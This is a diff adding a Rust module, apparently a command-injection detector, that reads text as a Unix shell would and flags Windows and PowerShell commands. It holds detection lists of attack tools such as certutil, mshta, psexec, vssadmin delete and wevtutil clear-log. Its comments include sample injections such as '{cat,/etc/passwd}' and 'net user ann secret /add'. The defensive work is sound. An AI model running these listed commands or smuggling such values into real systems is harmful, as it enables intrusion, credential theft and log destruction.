@@ -1,0 +1,1665 @@
+//! Reads a text as the shell of Linux and other Unix systems reads a line, and says whether a command in it would run.
+//!
+//! A rule knows the signs of a command, such as a semicolon with a name behind it. A shell has to understand the rest of the line too: if one
+//! quote or bracket does not close, it runs nothing of that line. So the text is read to its end, once for each place where a program
+//! may have put it: as a command of its own, as an argument, and inside each kind of quotes.
+use super::{
+    effort,
+    names::{self, Use},
+};
+use memchr::memmem;
+
+/// Commands within commands. Nobody who writes a text goes further.
+const DEEPEST: usize = 24;
+/// In a text up to this length a command within the line counts at once: what the program writes behind the text may complete the line. Random
+/// signs, as a program for the protection from robots sends them, have a command in some place, but no shell would take such a line.
+const SHORT: usize = 256;
+/// The name of a command and its arguments are not longer.
+const LONGEST: usize = 256;
+
+/// Folders in which programs are, or in which an attacker can have put one.
+const FOLDERS: [&[u8]; 16] = [
+    b"bin", b"sbin", b"usr", b"tmp", b"var", b"dev", b"opt", b"etc", b"lib", b"lib64", b"root", b"proc", b"run", b"srv", b"mnt", b"private",
+];
+
+/// Why a text is not read to its end.
+#[derive(Debug, PartialEq)]
+enum Stop {
+    /// The shell refuses the line.
+    Broken,
+    /// It is too deep to tell.
+    Unclear,
+    /// There is a command within the line, and the text is short.
+    Runs,
+}
+
+type Read<T> = Result<T, Stop>;
+
+/// What a word comes to once its quotes are gone.
+#[derive(Default)]
+struct Word {
+    text: Vec<u8>,
+    /// Part of it is known only when it runs.
+    hidden: bool,
+    /// `$0` stands in it, which is the shell itself.
+    itself: bool,
+    /// Braces make several words of it, as in {cat,/etc/passwd}.
+    several: bool,
+    /// Something in it was quoted, so it is no word of the language and no assignment.
+    quoted: bool,
+}
+
+impl Word {
+    fn push(&mut self, c: u8) {
+        if self.text.len() < LONGEST {
+            self.text.push(c);
+        }
+    }
+
+    /// `name=value` before a command.
+    fn assigned(&self) -> Option<&[u8]> {
+        let end = self.text.iter().position(|c| !c.is_ascii_alphanumeric() && *c != b'_')?;
+        let is_one = end > 0 && !self.text[0].is_ascii_digit() && matches!(&self.text[end..], [b'=', ..] | [b'+', b'=', ..] | [b'[', ..]);
+        (is_one && !self.quoted || is_one && self.text.contains(&b'=')).then(|| &self.text[..end])
+    }
+
+    /// Whether it could be part of a sentence.
+    fn is_plain(&self) -> bool {
+        let end = self.text.iter().rposition(|c| !matches!(c, b',' | b'.' | b'!' | b'?' | b':' | b')')).map_or(0, |n| n + 1);
+        !self.hidden
+            && self.text[..end].iter().all(|c| c.is_ascii_alphanumeric() || *c >= 0x80 || matches!(c, b'\'' | b'-' | b'_' | b':'))
+            && !self.text.starts_with(b"-")
+    }
+}
+
+/// A block of the language that is open, and the word that has to come next.
+#[derive(Clone, Copy, PartialEq)]
+enum Block {
+    Then,
+    Fi,
+    Do,
+    Done,
+    Brace,
+}
+
+/// Which names a shell knows.
+type Names = fn(&[u8]) -> Option<Use>;
+
+struct Reader<'a> {
+    s: &'a [u8],
+    names: Names,
+    at: usize,
+    depth: usize,
+    /// A command that would run, in a line that is not over yet.
+    found: bool,
+    /// The names that the text itself gives a value.
+    assigned: Vec<Vec<u8>>,
+    /// A bracket was closed that is open around the text.
+    closed: bool,
+    /// How many signs may be read a second time.
+    again: usize,
+    /// The next command reads what another one says.
+    piped: bool,
+    /// It is a command whose result becomes a part of the line.
+    within: bool,
+}
+
+/// Whether `s` is the name of a file with its folders and nothing else. Only one in a folder of programs is a command, or one that is a script.
+fn is_only_file(s: &[u8]) -> bool {
+    let s = s.trim_ascii();
+    let (folder, name) = s.split_at(s.iter().rposition(|c| *c == b'/').map_or(0, |n| n + 1));
+    let is_path = s.starts_with(b"/")
+        || [&b"./"[..], b"../", b"~/"].iter().any(|start| s.starts_with(start)) && !is_script(name) && name.contains(&b'.');
+    is_path
+        && s.iter().all(|c| c.is_ascii_alphanumeric() || b"/._-+,:@%=".contains(c))
+        && ![&b"bin/"[..], b"sbin/", b"libexec/"].iter().any(|name| folder.ends_with(name))
+}
+
+/// Whether a file is one that a shell or Windows would run, by its name.
+fn is_script(name: &[u8]) -> bool {
+    let ending = name.iter().rposition(|c| *c == b'.').map_or(&b""[..], |n| &name[n + 1..]);
+    ["sh", "bash", "ksh", "zsh", "pl", "py", "rb", "cgi", "bin", "run", "elf", "out", "exe", "com", "bat", "cmd", "ps1", "vbs", "jar"]
+        .iter()
+        .any(|known| ending.eq_ignore_ascii_case(known.as_bytes()))
+}
+
+/// Whether the whole text is what developers do with what they have: `npm ci && npm run build`. Nothing in it is fetched by a name or an address, so there
+/// is nothing in it for anybody else. Other options than these may name a program.
+fn builds(s: &[u8]) -> bool {
+    /// Programs, what they are told to do, and whether a name may follow, as in `npm run build`.
+    const STEPS: [(&[&str], &[&str], bool); 9] = [
+        (&["npm", "pnpm", "yarn", "bun"], &["run", "test", "start", "build", "dev", "lint"], true),
+        (&["npm", "pnpm", "yarn", "bun", "composer", "bundle"], &["install", "ci", "i"], false),
+        (&["pip", "pip3"], &["install", "requirements.txt"], false),
+        (&["cargo"], &["build", "check", "test", "clippy", "fmt", "doc", "run"], true),
+        (&["go"], &["build", "test", "vet", "./..."], false),
+        (&["git"], &["pull", "fetch", "status"], true),
+        (&["docker-compose", "compose"], &["up", "build", "pull", "restart", "ps", "logs"], true),
+        (
+            &["mvn", "./mvnw", "gradle", "./gradlew"],
+            &["clean", "compile", "test", "package", "verify", "install", "deploy", "build", "assemble", "check"],
+            false,
+        ),
+        (&["make", "./configure"], &[], true),
+    ];
+    const OPTIONS: [&str; 27] = [
+        "--",
+        "-d",
+        "-j",
+        "-r",
+        "-U",
+        "-B",
+        "-v",
+        "-V",
+        "-q",
+        "--build",
+        "--prod",
+        "--production",
+        "--release",
+        "--watch",
+        "--ci",
+        "--force",
+        "--frozen-lockfile",
+        "--legacy-peer-deps",
+        "--no-cache",
+        "--no-dev",
+        "--no-audit",
+        "--optimize-autoloader",
+        "--omit=dev",
+        "--remove-orphans",
+        "--upgrade",
+        "--workspace",
+        "-DskipTests",
+    ];
+    let is_option =
+        |word: &str| OPTIONS.contains(&word) || word.strip_prefix("-j").is_some_and(|count| count.bytes().all(|c| c.is_ascii_digit()));
+    let is_plain = |word: &str| word.bytes().all(|c| c.is_ascii_alphanumeric() || b"_-:".contains(&c));
+    let is_step = |step: &str| {
+        let mut words = step.split_whitespace().skip_while(|word| matches!(*word, "sudo" | "docker"));
+        let Some(program) = words.next() else { return false };
+        if program == "cd" {
+            // Where somebody else can leave a file there may be another project.
+            return words.next().is_some_and(|folder| folder == ".." || folder.split('/').all(|part| !part.is_empty() && is_plain(part)))
+                && words.next().is_none();
+        }
+        let mut words = words.filter(|word| !is_option(word));
+        let Some(order) = words.next() else { return STEPS.iter().any(|(programs, ..)| programs.contains(&program)) };
+        let words: Vec<&str> = words.collect();
+        STEPS.iter().any(|(programs, orders, may_follow)| {
+            let is_name = |word: &str| is_plain(word) && !word.starts_with('-');
+            let is_order = |word: &str| orders.contains(&word) || orders.is_empty() && is_name(word);
+            programs.contains(&program)
+                && is_order(order)
+                && words.iter().all(|word| if *may_follow { is_name(word) } else { is_order(word) })
+        })
+    };
+    s.len() <= 1024
+        && std::str::from_utf8(s).is_ok_and(|text| text.trim().split(['\n', ';']).flat_map(|line| line.split("&&")).all(is_step))
+}
+
+/// Whether a shell would run something in `s`.
+pub fn runs(s: &[u8]) -> bool {
+    if is_only_file(s) || is_told(s) || builds(s) {
+        return false;
+    }
+    // Some programs make a new line of a return.
+    if s.iter().zip(s.iter().skip(1).chain([&b'\n'])).any(|(c, next)| *c == b'\r' && *next != b'\n')
+        && in_any_place(&s.iter().map(|c| if *c == b'\r' { b'\n' } else { *c }).collect::<Vec<_>>(), names::of_unix)
+    {
+        return true;
+    }
+    // Some programs read \n as a new line first.
+    if memmem::find(s, b"\\n").is_some() {
+        let mut lines = Vec::with_capacity(s.len());
+        let mut rest = s;
+        while let Some(at) = memmem::find(rest, b"\\n") {
+            lines.extend_from_slice(&rest[..at]);
+            lines.push(b'\n');
+            rest = &rest[at + 2..];
+        }
+        lines.extend_from_slice(rest);
+        if in_any_place(&lines, names::of_unix) {
+            return true;
+        }
+    }
+    // A + that stands for a blank, in a text that was written so twice
+    let is_twice = s.contains(&b'+') && !s.contains(&b' ') && s.iter().any(|c| b";|&$`\n".contains(c));
+    in_any_place(s, names::of_unix)
+        || is_twice && in_any_place(&s.iter().map(|c| if *c == b'+' { b' ' } else { *c }).collect::<Vec<_>>(), names::of_unix)
+}
+
+/// Whether the text is about a command and no order: "curl is not working", "nmap tutorial for beginners". It has three words and more, nothing else,
+/// and one of the first joins the others. A word with a point or a slash in it may be a file or an address, with which a command does something.
+fn is_told(s: &[u8]) -> bool {
+    /// Words that hold a sentence or a title together.
+    const JOINING: [&str; 32] = [
+        "is",
+        "are",
+        "was",
+        "were",
+        "and",
+        "or",
+        "vs",
+        "versus",
+        "not",
+        "does",
+        "has",
+        "will",
+        "can",
+        "cannot",
+        "the",
+        "of",
+        "with",
+        "without",
+        "how",
+        "why",
+        "which",
+        "for",
+        "tutorial",
+        "command",
+        "commands",
+        "error",
+        "release",
+        "cheat",
+        "example",
+        "examples",
+        "documentation",
+        "alternatives",
+    ];
+    let words = || s.split(|c| *c == b' ').filter(|word| !word.is_empty());
+    let is_word = |word: &[u8]| {
+        let word = word.strip_suffix(b"?").or_else(|| word.strip_suffix(b",")).or_else(|| word.strip_suffix(b".")).unwrap_or(word);
+        !word.is_empty() && word.iter().all(|c| c.is_ascii_alphanumeric() || *c >= 0x80)
+    };
+    s.len() < 512
+        && words().nth(2).is_some()
+        && words().all(is_word)
+        && words().skip(1).take(2).any(|word| JOINING.iter().any(|known| word.eq_ignore_ascii_case(known.as_bytes())))
+}
+
+/// Whether a shell would run something in `s` that stands behind another command, or within one of its arguments.
+pub fn runs_behind(s: &[u8]) -> bool {
+    !is_only_file(s) && !builds(s) && reads(s, names::of_unix, false)
+}
+
+/// Whether `s`, which a program gives to a shell as a whole, begins with a command that it knows.
+pub fn is_command_line(s: &[u8]) -> bool {
+    let line = s.trim_ascii_start();
+    let name = &line
+        [..line.iter().position(|c| !c.is_ascii_alphanumeric() && !matches!(c, b'/' | b'.' | b'-' | b'_' | b'+')).unwrap_or(line.len())];
+    let ends = line.get(name.len()).is_none_or(|c| matches!(c, b' ' | b'\t' | b'\n' | b';' | b'|' | b'&' | b'>' | b'<' | b'$'));
+    let name = name.rsplit(|c| *c == b'/').next().unwrap_or(name);
+    if !ends || name.len() < 2 || names::of_unix(name).is_none() {
+        return reads(s, names::of_unix, true);
+    }
+    // The rest has to be a line of commands as well.
+    let mut r = Reader {
+        s: line,
+        names: names::of_unix,
+        at: 0,
+        depth: 0,
+        found: false,
+        assigned: Vec::new(),
+        closed: true,
+        again: 4096 + 4 * s.len(),
+        piped: false,
+        within: false,
+    };
+    !matches!(r.whole(true), Err(Stop::Broken))
+}
+
+/// Programs of Windows with what stands behind them when somebody uses them, and one sign for the beginning of a path or a switch.
+const ORDERS: [(&str, &[&str]); 30] = [
+    ("arp", &["-a"]),
+    ("attrib", &["+", "-", "\\"]),
+    ("cacls", &["\\"]),
+    ("cmd", &["/"]),
+    ("copy", &["\\"]),
+    ("del", &["/", "\\"]),
+    ("dir", &["/", "\\"]),
+    ("icacls", &["\\"]),
+    ("ipconfig", &["", "/"]),
+    ("move", &["\\"]),
+    (
+        "net",
+        &["view", "user", "users", "localgroup", "group", "share", "use", "start", "stop", "accounts", "session", "config", "statistics"],
+    ),
+    ("netsh", &["advfirewall", "firewall", "interface", "wlan", "winhttp"]),
+    ("netstat", &["", "-", "/"]),
+    ("ping", &["-", "/"]),
+    ("powershell", &["-", "/"]),
+    ("query", &["user", "session", "process"]),
+    ("rd", &["/"]),
+    ("reg", &["query", "add", "delete", "save", "export", "import"]),
+    ("rmdir", &["/"]),
+    ("rundll32", &["\\", "javascript", "url.dll", "shell32", "user32", "advpack"]),
+    ("sc", &["query", "create", "config", "start", "stop", "delete"]),
+    ("schtasks", &["/"]),
+    ("shutdown", &["/", "-"]),
+    ("systeminfo", &["", "/"]),
+    ("taskkill", &["/"]),
+    ("tasklist", &["", "/"]),
+    ("type", &["\\"]),
+    ("ver", &[""]),
+    ("whoami", &["", "/"]),
+    ("wmic", &["process", "os", "product", "service", "useraccount", "/"]),
+];
+
+/// Programs that do harm with what stands behind them, and whose names are no words. A sentence about them has other words there.
+const TOOLS: [(&str, &[&str]); 24] = [
+    ("appcmd", &["list", "add", "set", "/"]),
+    ("bcdedit", &["/"]),
+    ("bitsadmin", &["/"]),
+    ("certreq", &["-", "/"]),
+    ("certutil", &["-", "/"]),
+    ("cmstp", &["/"]),
+    ("cscript", &["/", "."]),
+    ("dsquery", &["user", "computer", "group", "server", "ou", "site", "subnet", "*", "-"]),
+    ("forfiles", &["/"]),
+    ("fsutil", &["file", "fsinfo", "volume", "usn"]),
+    ("gpresult", &["/"]),
+    ("ldifde", &["-"]),
+    ("mshta", &[".", "vbscript", "javascript"]),
+    ("msiexec", &["/", "-"]),
+    ("nltest", &["/"]),
+    ("ntdsutil", &["snapshot", "ac", "activate", "ifm", "\"ac"]),
+    ("psexec", &["\\", "-", "/"]),
+    ("pwsh", &["-", "/"]),
+    ("regsvr32", &["/", "\\", "."]),
+    ("vssadmin", &["list", "create", "delete", "resize"]),
+    ("wbadmin", &["delete", "start", "get"]),
+    ("wevtutil", &["cl", "clear-log", "qe", "query-events", "el", "enum-logs", "gl", "epl", "sl"]),
+    ("winrs", &["-", "/"]),
+    ("wscript", &["/", "."]),
+];
+
+/// What PowerShell does and what it does that with: `Get-Process`
+const VERBS: [&str; 34] = [
+    "add",
+    "clear",
+    "compress",
+    "convertfrom",
+    "convertto",
+    "copy",
+    "disable",
+    "enable",
+    "enter",
+    "expand",
+    "export",
+    "foreach",
+    "format",
+    "get",
+    "import",
+    "install",
+    "invoke",
+    "move",
+    "new",
+    "out",
+    "register",
+    "remove",
+    "rename",
+    "resolve",
+    "restart",
+    "resume",
+    "select",
+    "set",
+    "start",
+    "stop",
+    "suspend",
+    "test",
+    "where",
+    "write",
+];
+const NOUNS: [&str; 62] = [
+    "acl",
+    "adcomputer",
+    "addomain",
+    "adgroup",
+    "aduser",
+    "bitstransfer",
+    "childitem",
+    "ciminstance",
+    "cimmethod",
+    "clixml",
+    "command",
+    "computer",
+    "computerinfo",
+    "content",
+    "culture",
+    "dnsclientcache",
+    "dnsname",
+    "eventlog",
+    "executionpolicy",
+    "expression",
+    "history",
+    "host",
+    "hotfix",
+    "item",
+    "itemproperty",
+    "job",
+    "localgroup",
+    "localgroupmember",
+    "localuser",
+    "member",
+    "module",
+    "mpcomputerstatus",
+    "mppreference",
+    "netadapter",
+    "netfirewallrule",
+    "netipaddress",
+    "netipconfiguration",
+    "nettcpconnection",
+    "netneighbor",
+    "netroute",
+    "null",
+    "object",
+    "process",
+    "psdrive",
+    "pssession",
+    "psreadlineoption",
+    "restmethod",
+    "scheduledtask",
+    "securestring",
+    "service",
+    "smbshare",
+    "string",
+    "tcpconnection",
+    "type",
+    "variable",
+    "volume",
+    "webrequest",
+    "winevent",
+    "wmimethod",
+    "wmiobject",
+    "wmievent",
+    "zipfile",
+];
+
+/// The name at the start of a line and what stands behind it, without `^` and `""`, which the command line of Windows drops. The last value says
+/// whether there were any within the name.
+fn windows_name(line: &[u8]) -> (Vec<u8>, &[u8], bool) {
+    let mut name = Vec::new();
+    let mut at = 0;
+    while at < line.len() && name.len() < 40 {
+        match &line[at..] {
+            [b'^', ..] => at += 1,
+            [b'"', b'"', ..] => at += 2,
+            [c, ..] if c.is_ascii_alphanumeric() || matches!(c, b'.' | b'-' | b'_') => {
+                name.push(c.to_ascii_lowercase());
+                at += 1;
+            }
+            _ => break,
+        }
+    }
+    let is_split = at > name.len() && name.len() > 2;
+    (name, &line[at..], is_split)
+}
+
+/// Whether PowerShell knows this name: `invoke-webrequest`
+fn is_cmdlet(name: &[u8]) -> bool {
+    let among = |names: &[&str], name: &[u8]| names.iter().any(|known| name == known.as_bytes());
+    name.iter().position(|c| *c == b'-').is_some_and(|dash| among(&VERBS, &name[..dash]) && among(&NOUNS, &name[dash + 1..]))
+}
+
+/// Whether `s` uses a program of Windows as nobody writes it in a sentence: `& ipconfig /all`, `dir C:\Users`. Without anything behind them
+/// they count only behind a sign that begins a command.
+pub fn orders_windows(s: &[u8]) -> bool {
+    let mut is_behind = false;
+    s.split(|c| matches!(c, b'&' | b'|' | b';' | b'\n' | b'\r')).enumerate().any(|(n, line)| {
+        let line = line.trim_ascii();
+        let (name, rest, is_split) = windows_name(line);
+        is_behind |= n > 0;
+        if is_behind && line.get(..9).is_some_and(|name| name.eq_ignore_ascii_case(b"%comspec%")) {
+            return true;
+        }
+        let (name, is_file) = name.strip_suffix(b".exe").map_or((&name[..], false), |name| (name, true));
+        if name.len() < 2 {
+            return false;
+        }
+        let word = rest.trim_ascii_start();
+        let is_apart = word.len() < rest.len() || rest.starts_with(b"/");
+        let word = &word[..word.iter().position(|c| matches!(c, b' ' | b'\t')).unwrap_or(word.len())];
+        // A short name stands in random signs too, so in a longer text something has to follow it: `&dir c:`
+        let is_random = name.len() < 5
+            && s.len() > 64
+            && !word.first().is_some_and(|c| is_apart && (c.is_ascii_alphanumeric() || b"/-\\%\"'$(.".contains(c)));
+        let is_over = !is_random && matches!(rest.first(), None | Some(b' ' | b'\t' | b'"' | b'\'' | b'>' | b'<' | b'(' | b')'));
+        let is_known = || {
+            names::of_windows(name).is_some() || is_file && [&b"calc"[..], b"notepad", b"mspaint", b"explorer", b"iexplore"].contains(&name)
+        };
+        // wh^oami
+        if is_split && is_over && is_known() && (is_behind || !word.is_empty() || name.len() > 4) {
+            return true;
+        }
+        // example.com is the name of a site.
+        let is_elsewhere = name.ends_with(b".com") || name == b"ftp" || name == b"cipher";
+        if is_file && is_over && is_known() || is_behind && is_over && !is_elsewhere && names::of_windows(name) == Some(Use::Always) {
+            return true;
+        }
+        if is_cmdlet(name) && is_over {
+            // new-item and set-location are names of other things too.
+            let is_sure = [
+                &b"webrequest"[..],
+                b"restmethod",
+                b"expression",
+                b"wmiobject",
+                b"ciminstance",
+                b"childitem",
+                b"itemproperty",
+                b"securestring",
+                b"mppreference",
+                b"localuser",
+                b"eventlog",
+            ]
+            .iter()
+            .any(|noun| name.ends_with(noun));
+            return is_behind
+                || is_sure && !word.is_empty()
+                || word.first().is_some_and(|c| b"-$(\"'\\/".contains(c))
+                || word.contains(&b'.');
+        }
+        let is_tool = |word: &[u8]| {
+            TOOLS.iter().find(|(known, _)| name == known.as_bytes()).is_some_and(|(_, uses)| {
+                uses.iter().any(|known| match *known {
+                    "/" | "-" | "*" | "\\" => word.starts_with(known.as_bytes()),
+                    // An address, or a file
+                    "." => {
+                        memmem::find(word, b"//").is_some()
+                            || word.contains(&b'\\')
+                            || is_script(word)
+                            || word.ends_with(b".js")
+                            || word.ends_with(b".hta")
+                            || word.ends_with(b".sct")
+                    }
+                    known => word.eq_ignore_ascii_case(known.as_bytes()),
+                })
+            })
+        };
+        if is_apart && (is_tool(word) || is_behind && name == b"start" && is_script(word)) {
+            return true;
+        }
+        let Some((_, uses)) = ORDERS.iter().find(|(known, _)| name == known.as_bytes()) else { return false };
+        uses.iter().any(|known| match *known {
+            "" => rest.is_empty() && is_behind,
+            // C:\, \\server and %TEMP%, and behind another command also *.log and C:
+            "\\" => {
+                is_apart
+                    && (is_behind
+                        && (word.starts_with(b"*.") || name != b"type" && matches!(word, [drive, b':'] if drive.is_ascii_alphabetic()))
+                        || matches!(word, [drive, b':', b'\\' | b'/', ..] if drive.is_ascii_alphabetic())
+                        || word.starts_with(b"\\\\")
+                        || word.len() > 2 && word.starts_with(b"%") && word.ends_with(b"%"))
+            }
+            "/" | "-" | "+" => {
+                is_apart
+                    && word.starts_with(known.as_bytes())
+                    && word.get(1).is_some_and(|c| c.is_ascii_alphabetic() || *c == b'?')
+                    && word.len() < 16
+                    && word.iter().all(|c| c.is_ascii_alphanumeric() || b"/-+?:\\.%\"'*_=,^".contains(c))
+            }
+            // net user ann secret /add
+            known => {
+                is_apart
+                    && word.eq_ignore_ascii_case(known.as_bytes())
+                    && (is_behind || known.starts_with('-') || memmem::find(rest, b" /").is_some())
+            }
+        })
+    })
+}
+
+fn in_any_place(s: &[u8], names: Names) -> bool {
+    let within = |quote: u8| reads(&[&[quote], s, &[quote]].concat(), names, false);
+    reads(s, names, true)
+        || reads(s, names, false)
+        || s.iter().any(|c| matches!(c, b'"' | b'`' | b'$')) && within(b'"')
+        || s.contains(&b'\'') && within(b'\'')
+}
+
+/// `ours`: the text begins with the name of a command, not with one of its arguments.
+fn reads(s: &[u8], names: Names, ours: bool) -> bool {
+    let mut r = Reader {
+        s,
+        names,
+        at: 0,
+        depth: 0,
+        found: false,
+        assigned: Vec::new(),
+        closed: false,
+        again: 4096 + 4 * s.len(),
+        piped: false,
+        within: false,
+    };
+    match r.whole(ours) {
+        Ok(()) => r.found,
+        Err(Stop::Broken) => false,
+        Err(Stop::Unclear | Stop::Runs) => true,
+    }
+}
+
+impl Reader<'_> {
+    fn peek(&self) -> Option<u8> {
+        self.s.get(self.at).copied()
+    }
+
+    fn follows(&self, text: &[u8]) -> bool {
+        self.s[self.at..].starts_with(text)
+    }
+
+    fn take(&mut self, text: &[u8]) -> bool {
+        let is = self.follows(text);
+        self.at += if is { text.len() } else { 0 };
+        is
+    }
+
+    fn blanks(&mut self) {
+        loop {
+            match self.peek() {
+                Some(b' ' | b'\t' | b'\r') => self.at += 1,
+                Some(b'\\') if self.follows(b"\\\n") => self.at += 2,
+                _ => return,
+            }
+        }
+    }
+
+    /// Reads the whole text.
+    fn whole(&mut self, ours: bool) -> Read<()> {
+        if effort::is_over() {
+            return Err(Stop::Unclear);
+        }
+        let again = self.again;
+        let read = self.list(None, ours);
+        effort::spend(self.at + again - self.again);
+        read
+    }
+
+    /// Reads commands up to `end`, or up to the end of the text.
+    fn list(&mut self, end: Option<u8>, mut ours: bool) -> Read<()> {
+        self.depth += 1;
+        if self.depth > DEEPEST {
+            return Err(Stop::Unclear);
+        }
+        let mut open = Vec::new();
+        // The first command may have begun before the text, so nothing of it has to be here.
+        let mut is_needed = ours && end.is_some();
+        loop {
+            // A command, or the rest of one.
+            let is_there = self.command(&mut open, ours, end)?;
+            self.blanks();
+            let c = self.peek();
+            if c.is_none() || end.is_some() && c == end {
+                // What comes after the text may complete it, but not what stands in brackets.
+                let is_whole = open.is_empty() && (is_there || end.is_none() || !is_needed);
+                if !is_whole || c.is_none() && end.is_some() {
+                    return Err(Stop::Broken);
+                }
+                self.at += usize::from(c.is_some());
+                self.depth -= 1;
+                return Ok(());
+            }
+            if !is_there && (is_needed || c == Some(b')')) && !matches!(c, Some(b'\n' | b'#')) {
+                return Err(Stop::Broken);
+            }
+            is_needed = match c {
+                Some(b'\n') => {
+                    self.at += 1;
+                    // The line is whole, so it runs, whatever comes after it.
+                    if end.is_none() && open.is_empty() && !is_needed && self.found {
+                        return Ok(());
+                    }
+                    is_needed && !is_there
+                }
+                Some(b'#') => {
+                    self.at = memchr::memchr(b'\n', &self.s[self.at..]).map_or(self.s.len(), |n| self.at + n);
+                    continue;
+                }
+                Some(b';') => {
+                    // ;; ends a part of `case`, in which the text may stand.
+                    self.at += if self.follows(b";;") { 2 } else { 1 };
+                    false
+                }
+                Some(b'&' | b'|') => {
+                    let is_joined = self.take(b"&&") || self.take(b"||") || {
+                        self.piped = self.take(b"|&") || self.take(b"|");
+                        self.piped
+                    };
+                    self.at += usize::from(!is_joined);
+                    is_joined
+                }
+                // Around the text a bracket may be open: $(program TEXT).
+                Some(b')') if end.is_none() && !self.closed && open.is_empty() => {
+                    self.closed = true;
+                    self.at += 1;
+                    false
+                }
+                _ => return Err(Stop::Broken),
+            };
+            // An empty command is a mistake: ; ; and & & and | |. After a line end it is none.
+            if c != Some(b'\n') && c != Some(b')') {
+                self.blanks();
+                if matches!(self.peek(), Some(b';' | b'&' | b'|')) {
+                    return Err(Stop::Broken);
+                }
+            }
+            ours = true;
+        }
+    }
+
+    /// `$(commands)`, whose result becomes a part of the line.
+    fn substitution(&mut self) -> Read<()> {
+        let is_empty = self.s[self.at..].iter().position(|c| !matches!(c, b' ' | b'\t')).is_some_and(|n| self.s[self.at + n] == b')');
+        if is_empty {
+            self.at += self.s[self.at..].iter().position(|c| *c == b')').map_or(0, |n| n + 1);
+            return Ok(());
+        }
+        let found = std::mem::take(&mut self.found);
+        // Nobody writes a sentence there.
+        let within = std::mem::replace(&mut self.within, true);
+        self.list(Some(b')'), true)?;
+        self.within = within;
+        if self.found && self.s.len() <= SHORT {
+            return Err(Stop::Runs);
+        }
+        self.found |= found;
+        Ok(())
+    }
+
+    /// Where a quote ends. One that is the last sign of the text is closed by what the program writes behind it.
+    fn is_last(&self) -> bool {
+        self.s[self.at..].iter().skip(1).all(u8::is_ascii_whitespace)
+    }
+
+    /// Reads one command. Returns whether there was any.
+    fn command(&mut self, open: &mut Vec<Block>, ours: bool, end: Option<u8>) -> Read<bool> {
+        let mut words: Vec<Word> = Vec::new();
+        let mut is_there = false;
+        let before = self.assigned.len();
+        // Something comes to its input.
+        let mut is_fed = std::mem::take(&mut self.piped);
+        // After a whole block only redirections may follow.
+        let mut is_over = false;
+        let mut is_sure = true;
+        loop {
+            self.blanks();
+            let Some(c) = self.peek() else { break };
+            match c {
+                b'\n' | b';' | b'|' => break,
+                b'&' if !self.follows(b"&>") => break,
+                b'#' => break,
+                b')' => break,
+                c if Some(c) == end => break,
+                b'(' => {
+                    // Only at the start of a command, or as the brackets of a function that gets its name here.
+                    if words.is_empty() && !is_there && ours {
+                        self.at += 1;
+                        if self.take(b"(") {
+                            self.arithmetic(b"))")?;
+                        } else {
+                            self.list(Some(b')'), true)?;
+                        }
+                        (is_there, is_over) = (true, true);
+                    } else if words.len() == 1 && ours && self.take(b"()") {
+                        words.clear();
+                        is_there = false;
+                    } else {
+                        return Err(Stop::Broken);
+                    }
+                    continue;
+                }
+                b'<' | b'>' if self.s.get(self.at + 1) != Some(&b'(') => {
+                    is_fed |= c == b'<';
+                    is_sure &= self.redirection()?;
+                    is_there = true;
+                    continue;
+                }
+                b'&' => {
+                    self.at += 1;
+                    self.redirection()?;
+                    is_there = true;
+                    continue;
+                }
+                _ => {}
+            }
+            if is_over {
+                return Err(Stop::Broken);
+            }
+            let word = self.word(end)?;
+            // A number right before a redirection belongs to it: 2>&1.
+            if matches!(self.peek(), Some(b'<' | b'>')) && !word.text.is_empty() && word.text.iter().all(u8::is_ascii_digit) {
+                continue;
+            }
+            is_there = true;
+            if words.is_empty() && ours {
+                match self.keyword(&word, open)? {
+                    Next::Command => {
+                        is_there = false;
+                        continue;
+                    }
+                    Next::End => {
+                        is_over = true;
+                        continue;
+                    }
+                    Next::Word => {}
+                }
+                if let Some(name) = word.assigned() {
+                    // A number is no program: x=10;y=20|$x
+                    if word.hidden || !matches!(&word.text[name.len()..], [b'=', value @ ..] if value.iter().all(u8::is_ascii_digit)) {
+                        self.assigned.push(name.to_vec());
+                    }
+                    continue;
+                }
+            }
+            words.push(word);
+        }
+        if ours && let Some((name, rest)) = words.split_first() {
+            let has_option = || rest.first().is_some_and(|word| word.text.starts_with(b"-"));
+            // Nothing is left of a name without a value, so the next word is the command: $x cat /etc/passwd
+            let is_nothing = |word: &Word| word.text.is_empty() && !word.quoted && !word.hidden;
+            let next = words.iter().position(|word| !is_nothing(word)).unwrap_or(0);
+            let is_next = || next > 0 && is_command(self.names, &words[next], &words[next + 1..]);
+            // $(which python), and not the $(file) of a script in a page
+            let is_within = || self.within && !rest.is_empty() && name.text.len() > 1 && (self.names)(&name.text).is_some();
+            // Random signs hold such things: `w>?HP[P`
+            let is_random = !is_sure && rest.is_empty() && name.text.len() < 3;
+            self.found |= !is_random && is_command(self.names, name, rest)
+                || name.itself && name.text.is_empty() && (is_fed || has_option())
+                || is_next()
+                || is_within();
+        }
+        // In the background or in a pipe it has values of its own: a=typekit&b=5|$a
+        if matches!(self.peek(), Some(b'&' | b'|')) && !self.follows(b"&&") && !self.follows(b"||") {
+            self.assigned.truncate(before);
+        }
+        Ok(is_there)
+    }
+
+    /// What a word of the language does at the start of a command.
+    fn keyword(&mut self, word: &Word, open: &mut Vec<Block>) -> Read<Next> {
+        if word.quoted || word.hidden {
+            return Ok(Next::Word);
+        }
+        let mut change = |from: Block, to: Option<Block>| {
+            if open.pop() != Some(from) {
+                return Err(Stop::Broken);
+            }
+            open.extend(to);
+            Ok(if to.is_some() { Next::Command } else { Next::End })
+        };
+        match &word.text[..] {
+            b"!" | b"time" | b"coproc" => Ok(Next::Command),
+            b"then" => change(Block::Then, Some(Block::Fi)),
+            b"elif" => change(Block::Fi, Some(Block::Then)),
+            b"else" => change(Block::Fi, Some(Block::Fi)),
+            b"fi" => change(Block::Fi, None),
+            b"do" => change(Block::Do, Some(Block::Done)),
+            b"done" => change(Block::Done, None),
+            b"}" => change(Block::Brace, None),
+            b"if" | b"while" | b"until" | b"{" => {
+                open.push(match word.text[0] {
+                    b'i' => Block::Then,
+                    b'{' => Block::Brace,
+                    _ => Block::Do,
+                });
+                Ok(Next::Command)
+            }
+            b"for" | b"select" => {
+                self.blanks();
+                if self.take(b"((") {
+                    self.arithmetic(b"))")?;
+                } else {
+                    let name = self.word(None)?;
+                    if name.quoted || name.text.is_empty() || !name.text.iter().all(|c| c.is_ascii_alphanumeric() || *c == b'_') {
+                        return Err(Stop::Broken);
+                    }
+                    self.blanks();
+                    if self.follows(b"in") {
+                        while !matches!(self.peek(), None | Some(b';' | b'\n')) {
+                            let start = self.at;
+                            self.word(None)?;
+                            // Only words stand there.
+                            if self.at == start {
